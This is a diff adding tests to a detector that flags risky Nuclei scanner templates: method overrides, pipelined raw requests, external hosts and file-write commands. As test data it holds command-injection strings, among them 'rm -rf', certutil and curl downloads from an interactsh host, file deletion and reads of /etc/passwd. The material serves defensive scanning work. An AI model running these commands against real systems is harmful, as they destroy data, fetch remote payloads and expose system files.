@@ -124,6 +124,55 @@ def test_api_writes_get_actions_and_external_hosts():
     assert "external-host" in sig(tpl("e2", raw("POST https://login.example.invalid/auth HTTP/1.1\n\na=1")))
 
 
+def _get(path: str) -> str:
+    return '\nhttp:\n  - method: GET\n    path:\n      - "{{BaseURL}}' + path + '"\n'
+
+
+def test_review_gaps_in_methods_raw_and_paths():
+    """Формы, которые детектор раньше пропускал (ревью сканера): raw одной строкой в кавычках, метод из
+    переменной, подмена метода заголовком и _method, path списком в строку."""
+    inline = '\nhttp:\n  - raw:\n      - "POST /api/items HTTP/1.1\\r\\nHost: {{Hostname}}\\r\\n\\r\\nname=1"\n'
+    assert sig(tpl("a", inline)) == {"post"}
+    inline_put = "\nhttp:\n  - raw:\n      - 'PUT /api/items/1 HTTP/1.1\\nHost: {{Hostname}}'\n"
+    assert "write-method" in sig(tpl("a", inline_put))
+    second = ('\nhttp:\n  - raw:\n      - "GET / HTTP/1.1\\r\\nHost: x\\r\\n\\r\\n'
+              'DELETE /api/u/1 HTTP/1.1\\r\\nHost: x"\n')
+    assert "write-method" in sig(tpl("a", second))  # второй запрос в той же строке (pipelining)
+    var = '\nhttp:\n  - method: "{{method}}"\n    path:\n      - "{{BaseURL}}/api/items"\n'
+    assert nucleisafe.signals(tpl("a", var))["write-method"] == "{{VAR}}"
+    assert "write-method" in sig(tpl("a", raw("{{verb}} /api/items HTTP/1.1\nHost: {{Hostname}}")))
+    override = raw("GET /api/items/1 HTTP/1.1\nHost: {{Hostname}}\nX-HTTP-Method-Override: DELETE")
+    assert nucleisafe.signals(tpl("a", override))["write-method"] == "DELETE"
+    assert "write-method" in sig(tpl("a", raw("GET /x HTTP/1.1\nX-Method-Override: PATCH")))
+    assert "write-method" in sig(tpl("a", _get("/api/items/1?_method=DELETE")))
+    assert "write-method" in sig(tpl("a", raw('POST /x HTTP/1.1\n\n{"_method": "PUT"}')))
+    assert sig(tpl("a", raw("GET /x HTTP/1.1\nX-HTTP-Method-Override: GET"))) == set()
+    listed = '\nhttp:\n  - method: GET\n    path: ["{{BaseURL}}/ok", "{{BaseURL}}/admin/delete?id=1"]\n'
+    assert nucleisafe.signals(tpl("a", listed))["get-action"] == "/admin/delete?id=1"
+    foreign = '\nhttp:\n  - method: GET\n    path: ["{{BaseURL}}/ok", "https://api.example.invalid/x"]\n'
+    assert nucleisafe.signals(tpl("a", foreign))["external-host"] == "https://api.example.invalid/x"
+    assert nucleisafe.foreign_target(tpl("a", foreign)) == "https://api.example.invalid/x"
+    assert sig(tpl("a", '\nhttp:\n  - method: GET\n    path: ["{{BaseURL}}/a", "{{BaseURL}}/b?q=1"]\n')) == set()
+
+
+def test_file_write_verbs():
+    """Глаголы записи и удаления файлов, которых не было в FILE_WRITE (каждая форма отдельно)."""
+    cases = ["; rm /tmp/f", ";rm -rf /var/www/x", "& del C:\\inetpub\\x.txt", "| erase c:/x.txt",
+             "Remove-Item C:/x.txt", "<?php @unlink(__FILE__); ?>", "curl http://{{interactsh-url}} -o /tmp/x",
+             "curl --output /tmp/x http://a", "certutil -urlcache -split -f http://{{interactsh-url}}/a a.exe",
+             "sed -i s/a/b/ /etc/x", "dd if=/dev/zero of=/tmp/x", "fs.appendFileSync('/tmp/x', d)",
+             "require('fs').appendFile('/tmp/x', d)", "fs.createWriteStream('/tmp/x')",
+             "System.IO.File.WriteAllBytes('c:/x', b)", "File.write('/tmp/x', 'a')"]
+    for cmd in cases:
+        body = raw("GET /cgi?c=" + cmd + " HTTP/1.1\nHost: {{Hostname}}")
+        assert "file-write" in sig(tpl("a", body)), cmd
+    # чтение и вывод без записи - не признак
+    for cmd in ["cat /etc/passwd", "curl http://{{interactsh-url}}", "type c:/windows/win.ini", "id", "whoami",
+                "certutil -hashfile x", "sed s/a/b/ /etc/hosts", "model=delete-me"]:
+        body = raw("GET /cgi?c=" + cmd + " HTTP/1.1\nHost: {{Hostname}}")
+        assert "file-write" not in sig(tpl("a", body)), cmd
+
+
 def test_network_templates():
     def net(data: str, kind: str = "") -> str:
         extra = f"\n        type: {kind}" if kind else ""
